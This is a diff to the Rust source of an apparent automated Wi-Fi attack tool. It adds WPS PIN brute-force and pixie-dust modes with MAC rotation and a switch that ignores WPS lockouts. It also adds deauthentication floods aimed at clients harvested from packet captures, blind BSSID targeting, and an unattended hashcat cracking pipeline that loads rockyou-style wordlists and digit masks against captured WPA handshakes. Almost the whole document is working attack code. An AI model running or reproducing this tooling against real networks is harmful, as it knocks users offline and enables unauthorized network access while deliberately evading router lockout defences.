@@ -1,7 +1,7 @@
 use atlas_core::{
     router_algorithms, ssid_key_candidates, Authorization, AuthorizationBasis, MacAddr,
 };
-use std::collections::HashSet;
+use std::collections::{HashMap, HashSet, VecDeque};
 use std::error::Error;
 use std::fs::{self, OpenOptions};
 use std::io::Write as _;
@@ -13,13 +13,15 @@ use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 use wifikit::adapter::{AdapterManager, AdapterRole};
 use wifikit::attacks::dos::{DosAttack, DosParams, DosType};
 use wifikit::attacks::pmkid::{filter_eligible_targets, PmkidAttack, PmkidParams};
-use wifikit::attacks::wps::{filter_wps_targets, WpsAttack, WpsAttackType, WpsParams};
+use wifikit::attacks::wps::{filter_wps_targets, WpsAttack, WpsAttackType, WpsParams, WpsStatus};
 use wifikit::core::adapter::scan_adapters;
 use wifikit::engine::export::{format_hc22000_eapol, format_hc22000_pmkid};
 use wifikit::pipeline::FrameGate;
 use wifikit::protocol::eapol::HandshakeQuality;
 use wifikit::scanner::{ScanConfig, Scanner};
-use wifikit::store::{Ap as WkAp, FrameStore};
+use wifikit::core::MacAddress;
+use wifikit::store::ap::WpsState as WkWpsState;
+use wifikit::store::{Ap as WkAp, FrameStore, Station};
 
 #[derive(Debug, Clone)]
 pub struct HuntOptions {
@@ -29,18 +31,33 @@ pub struct HuntOptions {
     pub output: PathBuf,
     pub scan_seconds: u64,
     pub dwell_ms: u64,
+    pub channels: Option<String>,
     pub target: Option<String>,
+    pub target_channel: Option<u8>,
+    pub target_ssid: Option<String>,
     pub exclude: Vec<String>,
     pub max_rounds: u64,
     pub pmkid_timeout_secs: u64,
     pub wps_timeout_secs: u64,
+    pub wps_mode: String,
+    pub wps_pin: Option<String>,
+    pub wps_max_attempts: u32,
+    pub wps_start_pin: Option<String>,
+    pub wps_attempt_delay_ms: u64,
+    pub wps_lockout_secs: u64,
+    pub wps_rotate_mac: bool,
+    pub wps_eap_timeout_ms: u64,
     pub deauth_seconds: u64,
+    pub deauth_settle_secs: u64,
+    pub deauth_clients: Vec<String>,
     pub skip_pmkid: bool,
     pub skip_wps: bool,
     pub skip_deauth: bool,
     pub wordlists: Vec<PathBuf>,
     pub include_hashes: Vec<PathBuf>,
     pub ssid_key_files: Vec<PathBuf>,
+    pub masks: Vec<String>,
+    pub unattended: bool,
 }
 
 fn load_ssid_keys(files: &[PathBuf], ssid: &str) -> Vec<String> {
@@ -211,6 +228,85 @@ fn write_state(
     }
 }
 
+fn parse_bssid(text: &str) -> Option<MacAddress> {
+    let parts: Vec<&str> = text.trim().split([':', '-']).collect();
+    if parts.len() != 6 {
+        return None;
+    }
+    let mut bytes = [0u8; 6];
+    for (index, part) in parts.iter().enumerate() {
+        bytes[index] = u8::from_str_radix(part, 16).ok()?;
+    }
+    Some(MacAddress::new(bytes))
+}
+
+
+fn mac_hex(mac: &[u8]) -> String {
+    mac.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+fn harvest_clients_from_pcap(path: &Path, our_mac: &MacAddress) -> HashMap<String, Vec<MacAddress>> {
+    let mut out: HashMap<String, Vec<MacAddress>> = HashMap::new();
+    let Ok(bytes) = fs::read(path) else { return out; };
+    if bytes.len() < 24 { return out; }
+    let magic = &bytes[0..4];
+    let (be, _ns) = match magic {
+        [0xD4, 0xC3, 0xB2, 0xA1] => (false, false),
+        [0xA1, 0xB2, 0xC3, 0xD4] => (true, false),
+        [0x4D, 0x3C, 0xB2, 0xA1] => (false, true),
+        [0xA1, 0xB2, 0x3C, 0x4D] => (true, true),
+        _ => return out,
+    };
+    let rd32 = |off: usize| -> u32 {
+        let c = &bytes[off..off + 4];
+        if be { u32::from_be_bytes([c[0], c[1], c[2], c[3]]) } else { u32::from_le_bytes([c[0], c[1], c[2], c[3]]) }
+    };
+    let link = rd32(20) & 0xffff;
+    let our = mac_hex(our_mac.as_bytes());
+    let mut off = 24usize;
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+    while off + 16 <= bytes.len() {
+        let incl = rd32(off + 8) as usize;
+        let start = off + 16;
+        let Some(end) = start.checked_add(incl).filter(|e| *e <= bytes.len()) else { break; };
+        let pkt = &bytes[start..end];
+        off = end;
+        let frame = if link == 127 {
+            if pkt.len() < 4 { continue; }
+            let rt = u16::from_le_bytes([pkt[2], pkt[3]]) as usize;
+            if pkt.len() < rt { continue; }
+            &pkt[rt..]
+        } else if link == 105 {
+            pkt
+        } else { continue; };
+        if frame.len() < 24 { continue; }
+        let fc0 = frame[0];
+        let fc1 = frame[1];
+        if ((fc0 >> 2) & 3) != 2 { continue; }
+        let tods = (fc1 & 1) != 0;
+        let fromds = (fc1 & 2) != 0;
+        let (b, c) = if tods && !fromds {
+            (mac_hex(&frame[4..10]), mac_hex(&frame[10..16]))
+        } else if fromds && !tods {
+            (mac_hex(&frame[10..16]), mac_hex(&frame[4..10]))
+        } else { continue; };
+        if c == our || c == b || c.starts_with("01") || c.starts_with("33") || c == "ffffffffffff" { continue; }
+        if !seen.insert((b.clone(), c.clone())) { continue; }
+        let mut mac_bytes = [0u8; 6];
+        let mut ok = true;
+        for i in 0..6 {
+            match u8::from_str_radix(&c[i * 2..i * 2 + 2], 16) {
+                Ok(v) => mac_bytes[i] = v,
+                Err(_) => { ok = false; break; }
+            }
+        }
+        if ok {
+            out.entry(b).or_default().push(MacAddress::new(mac_bytes));
+        }
+    }
+    out
+}
+
 fn matches_target(ap: &WkAp, target: &str) -> bool {
     let trimmed = target.trim();
     ap.ssid.eq_ignore_ascii_case(trimmed) || ap.bssid.to_string().eq_ignore_ascii_case(trimmed)
@@ -272,6 +368,52 @@ fn collect_hash_lines(
     let _ = pmkid_lines;
 }
 
+
+fn hashcat_device_args() -> Vec<&'static str> {
+    if cfg!(target_os = "macos") {
+        vec!["-d", "1"]
+    } else {
+        Vec::new()
+    }
+}
+
+fn clean_hash_file(hash_file: &Path, potfile: &Path) -> usize {
+    let mut removed = 0usize;
+    for _ in 0..64 {
+        let output = Command::new("hashcat")
+            .args(["-m", "22000", "--show", "--potfile-path"])
+            .arg(potfile)
+            .arg(hash_file)
+            .output();
+        let Ok(output) = output else { break };
+        let text = format!(
+            "{}{}",
+            String::from_utf8_lossy(&output.stderr),
+            String::from_utf8_lossy(&output.stdout)
+        );
+        let line_no = text
+            .split(" on line ")
+            .nth(1)
+            .and_then(|rest| rest.split(|c: char| !c.is_ascii_digit()).next())
+            .and_then(|digits| digits.parse::<usize>().ok());
+        let Some(line_no) = line_no else { break };
+        let Ok(contents) = fs::read_to_string(hash_file) else { break };
+        let lines: Vec<&str> = contents.lines().collect();
+        if line_no == 0 || line_no > lines.len() {
+            break;
+        }
+        let mut kept = Vec::with_capacity(lines.len() - 1);
+        for (index, line) in lines.into_iter().enumerate() {
+            if index + 1 != line_no {
+                kept.push(line);
+            }
+        }
+        let _ = fs::write(hash_file, format!("{}\n", kept.join("\n")));
+        removed += 1;
+    }
+    removed
+}
+
 fn shown_matches(hash_file: &Path, potfile: &Path) -> Vec<(String, String, String)> {
     let show = Command::new("hashcat")
         .args(["-m", "22000", "--show", "--potfile-path"])
@@ -302,11 +444,13 @@ fn run_candidates(
     candidates_file: &Path,
     potfile: &Path,
 ) -> Vec<(String, String, String)> {
-    let status = Command::new("hashcat")
+    let mut cmd = Command::new("hashcat");
+    cmd.args(hashcat_device_args())
         .args(["-m", "22000", "-a", "0", "--quiet", "--potfile-path"])
         .arg(potfile)
         .arg(hash_file)
-        .arg(candidates_file)
+        .arg(candidates_file);
+    let status = cmd
         .stdout(Stdio::null())
         .stderr(Stdio::null())
         .status();
@@ -361,30 +505,45 @@ fn spawn_hashcat_watcher(pid: u32, control_path: PathBuf) {
     });
 }
 
-fn spawn_wordlist_hashcat(
+#[derive(Clone, Debug)]
+enum CrackJob {
+    Wordlist(PathBuf),
+    Mask(String),
+}
+
+impl CrackJob {
+    fn label(&self) -> String {
+        match self {
+            CrackJob::Wordlist(p) => p.file_name().map(|n| n.to_string_lossy().to_string()).unwrap_or_else(|| p.display().to_string()),
+            CrackJob::Mask(m) => format!("mask:{m}"),
+        }
+    }
+}
+
+fn spawn_crack_job(
     output: &Path,
     hash_file: &Path,
-    wordlist: &Path,
+    job: &CrackJob,
     potfile: &Path,
     control_path: &Path,
 ) -> Option<Child> {
-    if !wordlist.exists() {
-        return None;
-    }
-    let child = Command::new("hashcat")
-        .args(["-m", "22000", "-a", "0", "--quiet", "--potfile-path"])
+    let mut cmd = Command::new("hashcat");
+    cmd.args(hashcat_device_args())
+        .args(["-m", "22000", "--quiet", "--potfile-path"])
         .arg(potfile)
-        .arg(hash_file)
-        .arg(wordlist)
-        .stdout(Stdio::null())
-        .stderr(Stdio::null())
-        .spawn()
-        .ok()?;
+        .arg(hash_file);
+    match job {
+        CrackJob::Wordlist(wordlist) => {
+            if !wordlist.exists() { return None; }
+            cmd.args(["-a", "0"]).arg(wordlist);
+        }
+        CrackJob::Mask(mask) => {
+            cmd.args(["-a", "3", mask]);
+        }
+    }
+    let child = cmd.stdout(Stdio::null()).stderr(Stdio::null()).spawn().ok()?;
     spawn_hashcat_watcher(child.id(), control_path.to_path_buf());
-    append_log(
-        &output.join("hashcat.log"),
-        &format!("started async wordlist {:?}", wordlist),
-    );
+    append_log(&output.join("hashcat.log"), &format!("started async job {}", job.label()));
     Some(child)
 }
 
@@ -437,7 +596,11 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         scan_5ghz: true,
         scan_6ghz: false,
         active: true,
-        custom_channels: None,
+        custom_channels: opts.channels.as_ref().map(|list| {
+            list.split(',')
+                .filter_map(|part| part.trim().parse::<u8>().ok())
+                .collect::<Vec<u8>>()
+        }).filter(|list| !list.is_empty()),
         channel_settle: Duration::from_millis(5),
     };
     let scanner = Arc::new(Scanner::new(config));
@@ -450,6 +613,45 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
     if opts.scan_seconds > 0 {
         println!("Warming up scan for {}s...", opts.scan_seconds);
         thread::sleep(Duration::from_secs(opts.scan_seconds));
+    }
+
+    let mut wordlists: Vec<PathBuf> = opts.wordlists.clone();
+    let mut ssid_key_files: Vec<PathBuf> = opts.ssid_key_files.clone();
+    let mut masks: Vec<String> = opts.masks.clone();
+    let mut auto_wordlists: Vec<PathBuf> = Vec::new();
+    if opts.unattended {
+        if let Ok(home) = std::env::var("HOME") {
+            let data_dir = PathBuf::from(&home).join(".atlas/data");
+            if let Ok(entries) = fs::read_dir(&data_dir) {
+                for entry in entries.flatten() {
+                    let path = entry.path();
+                    if !path.is_file() { continue; }
+                    let name = path.file_name().map(|n| n.to_string_lossy().to_lowercase()).unwrap_or_default();
+                    if name.ends_with(".txt") && (name.contains("rockyou") || name.contains("top100") || name.contains("top1m") || name.contains("weakpass") || name.contains("wpasec") || name.contains("password")) {
+                        auto_wordlists.push(path);
+                    }
+                }
+            }
+            for candidate in [data_dir.join("ssid-keys.tsv"), data_dir.join("ssid-keys.sample.tsv"), PathBuf::from("data/ssid-keys.tsv")] {
+                if candidate.exists() && !ssid_key_files.contains(&candidate) {
+                    ssid_key_files.push(candidate);
+                }
+            }
+        }
+        auto_wordlists.sort();
+        for path in auto_wordlists {
+            if !wordlists.contains(&path) { wordlists.push(path); }
+        }
+        if masks.is_empty() {
+            masks = vec![
+                "?d?d?d?d?d?d?d?d".to_string(),
+                "6?d?d?d?d?d?d?d?d".to_string(),
+                "7?d?d?d?d?d?d?d?d".to_string(),
+                "9?d?d?d?d?d?d?d?d".to_string(),
+                "?d?d?d?d?d?d?d?d?d".to_string(),
+            ];
+        }
+        println!("Unattended strategy: {} wordlist(s), {} mask(s), {} ssid-key file(s)", wordlists.len(), masks.len(), ssid_key_files.len());
     }
 
     let mut all_hash_lines: HashSet<String> = HashSet::new();
@@ -467,6 +669,40 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
     let hash_file = opts.output.join("hunt.hc22000");
     let candidates_file = opts.output.join("candidates.txt");
     let control_path = opts.output.join("control.json");
+    let mut crack_jobs: VecDeque<CrackJob> = VecDeque::new();
+    for path in &wordlists {
+        if path.exists() { crack_jobs.push_back(CrackJob::Wordlist(path.clone())); }
+    }
+    for mask in &masks {
+        crack_jobs.push_back(CrackJob::Mask(mask.clone()));
+    }
+    let mut wps_cooldown_until: HashMap<[u8; 6], Instant> = HashMap::new();
+    let mut wps_cooldown_meta: HashMap<[u8; 6], (u64, String)> = HashMap::new();
+    let cooldowns_path = opts.output.join("wps-cooldowns.json");
+    if let Ok(text) = fs::read_to_string(&cooldowns_path) {
+        if let Ok(value) = serde_json::from_str::<serde_json::Value>(&text) {
+            if let Some(obj) = value.as_object() {
+                let now_unix = SystemTime::now().duration_since(UNIX_EPOCH).map(|d| d.as_secs()).unwrap_or(0);
+                for (hex, entry) in obj {
+                    let until = entry.get("until_unix").and_then(|v| v.as_u64()).unwrap_or(0);
+                    if until <= now_unix { continue; }
+                    let reason = entry.get("reason").and_then(|v| v.as_str()).unwrap_or("").to_string();
+                    let mut bytes = [0u8; 6];
+                    let mut ok = hex.len() == 12;
+                    if ok {
+                        for i in 0..6 {
+                            if let Ok(v) = u8::from_str_radix(&hex[i*2..i*2+2], 16) { bytes[i] = v; } else { ok = false; break; }
+                        }
+                    }
+                    if ok {
+                        wps_cooldown_until.insert(bytes, Instant::now() + Duration::from_secs(until - now_unix));
+                        wps_cooldown_meta.insert(bytes, (until, reason));
+                    }
+                }
+            }
+        }
+    }
+    let wps_lockout_duration = Duration::from_secs(if opts.unattended { opts.wps_lockout_secs.max(1900) } else { opts.wps_lockout_secs });
     if !control_path.exists() {
         let initial = serde_json::json!({
             "deauth_enabled": true,
@@ -571,6 +807,21 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     .any(|excluded| matches_target(ap, excluded))
             });
         }
+        if selected_aps.is_empty() {
+            if let (Some(target), Some(channel)) = (&opts.target, opts.target_channel) {
+                if let Some(bssid) = parse_bssid(target) {
+                    let ssid = opts.target_ssid.clone().unwrap_or_default();
+                    let mut blind = WkAp::new_blind_target(bssid, ssid, channel);
+                    blind.rssi = -40;
+                    blind.wps_state = WkWpsState::Configured;
+                    blind.wps_version = 0x10;
+                    blind.security = wifikit::protocol::ieee80211::Security::Wpa2;
+                    blind.capability = 0x0431;
+                    blind.supported_rates = vec![0x82, 0x84, 0x8b, 0x96, 0x0c, 0x12, 0x18, 0x24];
+                    selected_aps.push(blind);
+                }
+            }
+        }
         println!(
             "Networks seen={} selected={} excluded={} frames={}",
             aps.len(),
@@ -615,7 +866,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     candidates.push(candidate);
                 }
             }
-            for candidate in load_ssid_keys(&opts.ssid_key_files, &ap.ssid) {
+            for candidate in load_ssid_keys(&ssid_key_files, &ap.ssid) {
                 if seen_candidates.insert(candidate.clone()) {
                     candidates.push(candidate);
                 }
@@ -697,12 +948,48 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         }
 
         if !opts.skip_wps {
+            let attack_type = match opts.wps_mode.to_ascii_lowercase().as_str() {
+                "pixie" | "pixie-dust" => WpsAttackType::PixieDust,
+                "brute" | "brute-force" => WpsAttackType::BruteForce,
+                "computed" | "computed-pin" => WpsAttackType::ComputedPin,
+                "null" | "null-pin" => WpsAttackType::NullPin,
+                "enrollee" | "offline-pin" => WpsAttackType::OfflinePin,
+                _ => WpsAttackType::Auto,
+            };
             let params = WpsParams {
-                attack_type: WpsAttackType::Auto,
-                eap_timeout: Duration::from_millis(1500),
+                attack_type,
+                single_pin: opts.wps_pin.clone(),
+                eap_timeout: Duration::from_millis(opts.wps_eap_timeout_ms.max(200)),
+                max_attempts: opts.wps_max_attempts,
+                start_pin: opts.wps_start_pin.clone(),
+                delay_between_attempts: Duration::from_millis(opts.wps_attempt_delay_ms),
+                lockout_delay: Duration::from_secs(opts.wps_lockout_secs),
+                rotate_mac: opts.wps_rotate_mac,
                 ..WpsParams::default()
             };
-            let targets = filter_wps_targets(&selected_aps, -95);
+            let cooldown_now = Instant::now();
+            let mut wps_candidates = selected_aps.clone();
+            if std::env::var("ATLAS_WPS_INCLUDE_LOCKED").is_ok() {
+                for ap in &mut wps_candidates { ap.wps_locked = false; }
+            }
+            let raw_targets: Vec<WkAp> = filter_wps_targets(&wps_candidates, -95)
+                .into_iter()
+                .filter(|ap| {
+                    wps_cooldown_until
+                        .get(&ap.bssid.0)
+                        .map(|until| cooldown_now >= *until)
+                        .unwrap_or(true)
+                })
+                .collect();
+            let mut seen_radios: HashSet<[u8; 5]> = HashSet::new();
+            let mut targets = Vec::new();
+            for ap in raw_targets {
+                let mut radio = [0u8; 5];
+                radio.copy_from_slice(&ap.bssid.0[1..6]);
+                if seen_radios.insert(radio) {
+                    targets.push(ap);
+                }
+            }
             println!("WPS targets: {}", targets.len());
             status.wps_targets = targets.len();
             status.phase = "wps".to_string();
@@ -730,12 +1017,46 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     }
                 }
                 let info = attack.info();
+                for result in &info.results {
+                    if result.status == WpsStatus::Locked {
+                        let duration = if result.detail.to_lowercase().contains("pbc-only") {
+                            Duration::from_secs(86400)
+                        } else {
+                            wps_lockout_duration
+                        };
+                        let until = Instant::now() + duration;
+                        wps_cooldown_until.insert(result.bssid.0, until);
+                        let until_unix = SystemTime::now().duration_since(UNIX_EPOCH).map(|d| d.as_secs()).unwrap_or(0) + duration.as_secs();
+                        wps_cooldown_meta.insert(result.bssid.0, (until_unix, result.detail.clone()));
+                        println!("  WPS cooldown {} {} ({})", result.ssid, result.bssid, result.detail);
+                    }
+                }
+                if !wps_cooldown_meta.is_empty() {
+                    let map: serde_json::Map<String, serde_json::Value> = wps_cooldown_meta.iter().map(|(b, (until, reason))| {
+                        let hex = b.iter().map(|x| format!("{x:02x}")).collect::<String>();
+                        (hex, serde_json::json!({"until_unix": until, "reason": reason}))
+                    }).collect();
+                    let _ = fs::write(&cooldowns_path, serde_json::to_string_pretty(&serde_json::Value::Object(map)).unwrap_or_default());
+                }
                 println!(
                     "WPS success={} pin_found={} psk_found={}",
                     info.success_count,
                     info.pin_found.is_some(),
                     info.psk_found.is_some()
                 );
+                println!(
+                    "WPS debug: status={:?} phase={:?} detail={:?} frames_sent={} frames_received={} results={}",
+                    info.status, info.phase, info.detail, info.frames_sent, info.frames_received, info.results.len()
+                );
+                println!("WPS pin_found={:?} psk_found={:?}", info.pin_found, info.psk_found);
+                println!("WPS progress: attempts={} lockouts={} current_pin={:?} half1_found={} half1_pin={:?}", info.attempts, info.lockouts_detected, info.current_pin, info.half1_found, info.half1_pin);
+                println!("WPS tx_feedback: acked={} nacked={} reports={} retries={}", info.tx_feedback.acked, info.tx_feedback.nacked, info.tx_feedback.total_reports, info.tx_feedback.total_retries);
+                for result in &info.results {
+                    println!(
+                        "  WPS result: {} {} status={:?} phase={:?} attempts={} mfr={:?} model={:?} detail={:?}",
+                        result.ssid, result.bssid, result.status, result.max_phase, result.attempts, result.manufacturer, result.model, result.detail
+                    );
+                }
                 status.wps_success = info.success_count;
                 status.phase = "deauth".to_string();
                 status.pcap_frames = gate.stats().pcap_frames_written;
@@ -777,6 +1098,11 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         }
 
         if !opts.skip_deauth && deauth_enabled {
+            let harvested_clients = harvest_clients_from_pcap(&pcap_path, &shared.mac());
+            let harvested_count: usize = harvested_clients.values().map(|v| v.len()).sum();
+            if harvested_count > 0 {
+                println!("Harvested {} client mappings from capture pcap", harvested_count);
+            }
             println!("Deauth sweep over {} selected APs", selected_aps.len());
             status.phase = "deauth".to_string();
             status.deauth_total = selected_aps.len();
@@ -806,31 +1132,88 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 {
                     continue;
                 }
-                let params = DosParams {
-                    attack_type: DosType::DeauthFlood,
-                    duration: Duration::from_secs(opts.deauth_seconds.max(1)),
-                    max_frames: 8,
-                    rx_poll_timeout: Duration::from_millis(80),
-                    cooldown: Duration::from_millis(400),
-                    ..DosParams::default()
-                };
-                let attack = DosAttack::new(params);
-                attack.start(shared.clone(), target.clone(), None);
-                let deadline = Instant::now() + Duration::from_secs(opts.deauth_seconds + 2);
-                while !attack.is_done() && Instant::now() < deadline {
-                    if !read_control(&control_path).0 {
-                        attack.signal_stop();
-                        break;
+                let target_bssid_hex: String = target.bssid.0.iter().map(|b| format!("{b:02x}")).collect();
+                let mut clients: Vec<MacAddress> = opts
+                    .deauth_clients
+                    .iter()
+                    .filter_map(|entry| {
+                        let (bssid, client) = entry.split_once('=')?;
+                        let bssid_hex = parse_bssid(bssid)?
+                            .0
+                            .iter()
+                            .map(|byte| format!("{byte:02x}"))
+                            .collect::<String>();
+                        if bssid_hex != target_bssid_hex {
+                            return None;
+                        }
+                        Some(parse_bssid(client)?)
+                    })
+                    .collect();
+                if let Some(extra) = harvested_clients.get(&target_bssid_hex) {
+                    for client in extra {
+                        if !clients.iter().any(|c| c.0 == client.0) {
+                            clients.push(*client);
+                        }
                     }
-                    thread::sleep(Duration::from_millis(80));
                 }
-                if !attack.is_done() {
-                    attack.signal_stop();
-                    thread::sleep(Duration::from_millis(80));
+                let mut total_sent = 0u64;
+                if clients.is_empty() {
+                    let params = DosParams {
+                        attack_type: DosType::DeauthFlood,
+                        duration: Duration::from_secs(opts.deauth_seconds.max(1)),
+                        max_frames: 1024,
+                        burst_count: 8,
+                        burst_pause: Duration::from_millis(400),
+                        rx_poll_timeout: Duration::from_millis(80),
+                        cooldown: Duration::from_millis(200),
+                        ..DosParams::default()
+                    };
+                    let attack = DosAttack::new(params);
+                    attack.start(shared.clone(), target.clone(), None);
+                    let deadline = Instant::now() + Duration::from_secs(opts.deauth_seconds + 2);
+                    while !attack.is_done() && Instant::now() < deadline {
+                        if !read_control(&control_path).0 {
+                            attack.signal_stop();
+                            break;
+                        }
+                        thread::sleep(Duration::from_millis(80));
+                    }
+                    if !attack.is_done() {
+                        attack.signal_stop();
+                        thread::sleep(Duration::from_millis(80));
+                    }
+                    total_sent += attack.info().frames_sent;
+                } else {
+                    for client in clients {
+                        let params = DosParams {
+                            attack_type: DosType::DeauthTargeted,
+                            duration: Duration::from_secs(opts.deauth_seconds.max(1)),
+                            max_frames: 1024,
+                            burst_count: 8,
+                            burst_pause: Duration::from_millis(400),
+                            rx_poll_timeout: Duration::from_millis(80),
+                            cooldown: Duration::from_millis(200),
+                            ..DosParams::default()
+                        };
+                        let attack = DosAttack::new(params);
+                        attack.start(shared.clone(), target.clone(), Some(Station::new(client, Instant::now())));
+                        let deadline = Instant::now() + Duration::from_secs(opts.deauth_seconds + 2);
+                        while !attack.is_done() && Instant::now() < deadline {
+                            if !read_control(&control_path).0 {
+                                attack.signal_stop();
+                                break;
+                            }
+                            thread::sleep(Duration::from_millis(80));
+                        }
+                        if !attack.is_done() {
+                            attack.signal_stop();
+                            thread::sleep(Duration::from_millis(80));
+                        }
+                        total_sent += attack.info().frames_sent;
+                    }
                 }
-                let info = attack.info();
-                if info.frames_sent > 0 {
-                    println!("  deauth {} frames_sent={}", target.ssid, info.frames_sent);
+                if total_sent > 0 {
+                    println!("  deauth {} frames_sent={}", target.ssid, total_sent);
                 }
                 status.deauth_done += 1;
                 status.pcap_frames = gate.stats().pcap_frames_written;
@@ -842,6 +1225,9 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &effective_excludes,
                     &status,
                 );
+                if opts.deauth_settle_secs > 0 {
+                    thread::sleep(Duration::from_secs(opts.deauth_settle_secs));
+                }
                 shared.unlock_channel();
             }
         } else if !opts.skip_deauth {
@@ -851,9 +1237,32 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 &format!("round {round}: deauth paused by control"),
             );
         }
-
         collect_hash_lines(&store, &mut all_hash_lines, &mut HashSet::new());
-        let mut sorted_hashes: Vec<String> = all_hash_lines.iter().cloned().collect();
+        let excluded_bssid_hex: HashSet<String> = effective_excludes
+            .iter()
+            .filter_map(|item| parse_bssid(item))
+            .map(|mac| {
+                mac.0.iter()
+                    .map(|byte| format!("{byte:02x}"))
+                    .collect::<String>()
+            })
+            .collect();
+        let excluded_ssid_hex: HashSet<String> = effective_excludes
+            .iter()
+            .filter(|item| parse_bssid(item).is_none())
+            .map(|item| item.trim().as_bytes().iter().map(|byte| format!("{byte:02x}")).collect::<String>())
+            .collect();
+        let mut sorted_hashes: Vec<String> = all_hash_lines
+            .iter()
+            .filter(|line| {
+                let fields: Vec<&str> = line.split('*').collect();
+                if fields.len() < 6 { return false; }
+                if excluded_bssid_hex.contains(fields[3]) { return false; }
+                if excluded_ssid_hex.contains(fields[5]) { return false; }
+                true
+            })
+            .cloned()
+            .collect();
         sorted_hashes.sort();
         status.phase = "cracking".to_string();
         status.deauth_done = status.deauth_total;
@@ -869,9 +1278,24 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         );
         if cracking_enabled && !sorted_hashes.is_empty() {
             fs::write(&hash_file, format!("{}\n", sorted_hashes.join("\n")))?;
+            let removed = clean_hash_file(&hash_file, &potfile);
+            if removed > 0 {
+                append_log(
+                    &log_path,
+                    &format!("round {round}: dropped {removed} invalid hc22000 line(s)"),
+                );
+                if let Ok(cleaned) = fs::read_to_string(&hash_file) {
+                    all_hash_lines = cleaned
+                        .lines()
+                        .filter(|line| line.starts_with("WPA*"))
+                        .map(str::to_string)
+                        .collect();
+                    status.hash_count = all_hash_lines.len();
+                }
+            }
             println!(
                 "Candidate crack pass on {} unique hashes",
-                sorted_hashes.len()
+                status.hash_count
             );
             let matches = run_candidates(&opts.output, &hash_file, &candidates_file, &potfile);
             if !matches.is_empty() {
@@ -889,16 +1313,24 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 append_log(&log_path, &format!("round {round} FOUND"));
                 break;
             }
-            if hashcat_job.is_none() && !opts.wordlists.is_empty() {
-                let wordlist = &opts.wordlists[(round as usize - 1) % opts.wordlists.len()];
-                println!("Starting async hashcat wordlist: {}", wordlist.display());
-                hashcat_job = spawn_wordlist_hashcat(
-                    &opts.output,
-                    &hash_file,
-                    wordlist,
-                    &potfile,
-                    &control_path,
-                );
+            if hashcat_job.is_none() && !crack_jobs.is_empty() {
+                let mut started_label: Option<String> = None;
+                while hashcat_job.is_none() {
+                    let Some(job) = crack_jobs.pop_front() else { break; };
+                    let label = job.label();
+                    println!("Starting async hashcat job: {label}");
+                    if let Some(child) = spawn_crack_job(
+                        &opts.output,
+                        &hash_file,
+                        &job,
+                        &potfile,
+                        &control_path,
+                    ) {
+                        hashcat_job = Some(child);
+                        started_label = Some(label);
+                        break;
+                    }
+                }
                 status.hashcat_running = hashcat_job.is_some();
                 status.hashcat_started_unix = status.hashcat_running.then(|| {
                     SystemTime::now()
@@ -906,12 +1338,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                         .map(|duration| duration.as_secs())
                         .unwrap_or(0)
                 });
-                status.hashcat_wordlist = Some(
-                    wordlist
-                        .file_name()
-                        .map(|name| name.to_string_lossy().to_string())
-                        .unwrap_or_default(),
-                );
+                status.hashcat_wordlist = started_label.clone();
                 write_state(
                     &opts.output,
                     &opts.scope,
@@ -919,10 +1346,12 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &effective_excludes,
                     &status,
                 );
-                append_log(
-                    &log_path,
-                    &format!("round {round}: hashcat started {}", wordlist.display()),
-                );
+                if let Some(label) = started_label {
+                    append_log(
+                        &log_path,
+                        &format!("round {round}: hashcat started {label}"),
+                    );
+                }
             }
         }
         append_log(
